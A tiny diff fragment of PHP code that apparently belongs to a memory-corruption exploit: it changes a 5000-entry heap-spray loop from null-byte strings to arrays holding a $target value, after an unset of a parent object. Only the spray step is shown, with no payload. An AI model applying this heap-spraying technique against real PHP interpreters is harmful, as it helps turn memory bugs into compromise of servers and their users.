@@ -28,7 +28,7 @@ unset($parent);
 
 $spray160 = [];
 for ($i = 0; $i < 5000; $i++) {
-    $spray160[] = str_repeat("\x00", 135);
+    $spray160[] = [$target, 0, 0, 0, 0, 0, 0, 0];
 }
 
 $arr = [10, 20, 30];
